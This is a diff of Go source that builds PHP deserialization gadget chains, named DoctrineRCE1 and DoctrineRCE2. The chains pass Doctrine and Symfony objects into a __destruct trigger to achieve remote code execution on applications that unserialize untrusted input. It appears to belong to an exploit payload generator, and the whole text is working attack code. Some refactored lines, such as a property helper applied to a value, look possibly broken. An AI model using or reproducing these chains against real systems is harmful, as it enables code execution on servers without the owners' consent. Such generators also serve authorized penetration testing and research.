@@ -9,44 +9,44 @@ package php
 // fire on Symfony MockFileSessionStorage hash collision through
 // MetadataBag. Wraps the code in <?php ... ?>. Vector: __destruct.
 func DoctrineRCE1(code string) []byte {
-	wrapped := "<?php " + code + " ?>"
+	wrapped := renderTemplate("wrap_plain", code)
 
 	mockSession := Object(
-		"Symfony\\Component\\HttpFoundation\\Session\\Storage\\MockFileSessionStorage",
-		Pub("started", Bool(true)),
-		Pub("savePath", Str("/tmp")),
-		Pub("id", Str("aaa")),
-		Pub("data", ArrayOf(Entry(Int(0), Str(wrapped)))),
-		Pub("metadataBag", Object(
-			"Symfony\\Component\\HttpFoundation\\Session\\Storage\\MetadataBag",
-			Pub("storageKey", Str("a")),
+		phpClass("Symfony.SessionMockFileSessionStorage"),
+		Pub(phpProp("started"), Bool(true)),
+		Pub(phpProp("savePath"), Str(phpLiteral("/tmp"))),
+		Pub(phpProp("id"), Str(phpLiteral("aaa"))),
+		Pub(phpProp("data"), ArrayOf(Entry(Int(0), Str(wrapped)))),
+		Pub(phpProp("metadataBag"), Object(
+			phpClass("Symfony.SessionMetadataBag"),
+			Pub(phpProp("storageKey"), Str(phpLiteral("a"))),
 		)),
 	)
 	firstAdapter := Object(
-		"Doctrine\\Common\\Cache\\Psr6\\CacheAdapter",
-		Pub("deferredItems", ArrayOf(
+		phpClass("Doctrine.CacheAdapter"),
+		Pub(phpProp("deferredItems"), ArrayOf(
 			Entry(Int(0), Object(
-				"Doctrine\\Common\\Cache\\Psr6\\TypedCacheItem",
-				Pub("expiry", Int(99999999999999999)),
-				Pub("value", Str("test")),
+				phpClass("Doctrine.TypedCacheItem"),
+				Pub(phpProp("expiry"), Int(99999999999999999)),
+				Pub(phpProp("value"), Str(phpProp("test"))),
 			)),
 		)),
-		Pub("loader", Int(1)),
-		Pub("cache", mockSession),
+		Pub(phpProp("loader"), Int(1)),
+		Pub(phpProp("cache"), mockSession),
 	)
 	secondAdapter := Object(
-		"Doctrine\\Common\\Cache\\Psr6\\CacheAdapter",
-		Pub("deferredItems", ArrayOf(
+		phpClass("Doctrine.CacheAdapter"),
+		Pub(phpProp("deferredItems"), ArrayOf(
 			Entry(Int(0), Object(
-				"Doctrine\\Common\\Cache\\Psr6\\TypedCacheItem",
-				Pub("expiry", Int(0)),
-				Pub("value", Str("test")),
+				phpClass("Doctrine.TypedCacheItem"),
+				Pub(phpProp("expiry"), Int(0)),
+				Pub(phpProp("value"), Str(phpProp("test"))),
 			)),
 		)),
-		Pub("loader", Int(1)),
-		Pub("cache", Object(
-			"Symfony\\Component\\Cache\\Adapter\\PhpArrayAdapter",
-			Pub("file", Str("/tmp/aaa.mocksess")),
+		Pub(phpProp("loader"), Int(1)),
+		Pub(phpProp("cache"), Object(
+			phpClass("Symfony.CachePhpArrayAdapter"),
+			Pub(phpProp("file"), Str(phpLiteral("/tmp/aaa.mocksess"))),
 		)),
 	)
 
@@ -64,17 +64,17 @@ func DoctrineRCE1(code string) []byte {
 // SchemaAssetsFilterManager. Vector: __destruct.
 func DoctrineRCE2(function, parameter string) []byte {
 	redis := Object(
-		"Symfony\\Component\\Cache\\Traits\\RedisProxy",
-		Pub("redis", Str(parameter)),
-		Pub("initializer", Object(
-			"Doctrine\\Bundle\\DoctrineBundle\\Dbal\\SchemaAssetsFilterManager",
-			Pub("schemaAssetFilters", ArrayOf(Entry(Int(0), Str(function)))),
+		phpClass("Symfony.CacheRedisProxy"),
+		Pub(phpProp("redis"), Str(parameter)),
+		Pub(phpProp("initializer"), Object(
+			phpClass("Doctrine.SchemaAssetsFilterManager"),
+			Pub(phpProp("schemaAssetFilters"), ArrayOf(Entry(Int(0), Str(function)))),
 		)),
 	)
 
 	return Dump(Object(
-		"Doctrine\\Common\\Cache\\Psr6\\CacheAdapter",
-		Pub("deferredItems", ArrayOf(Entry(Int(0), redis))),
-		Pub("loader", Int(1)),
+		phpClass("Doctrine.CacheAdapter"),
+		Pub(phpProp("deferredItems"), ArrayOf(Entry(Int(0), redis))),
+		Pub(phpProp("loader"), Int(1)),
 	))
 }
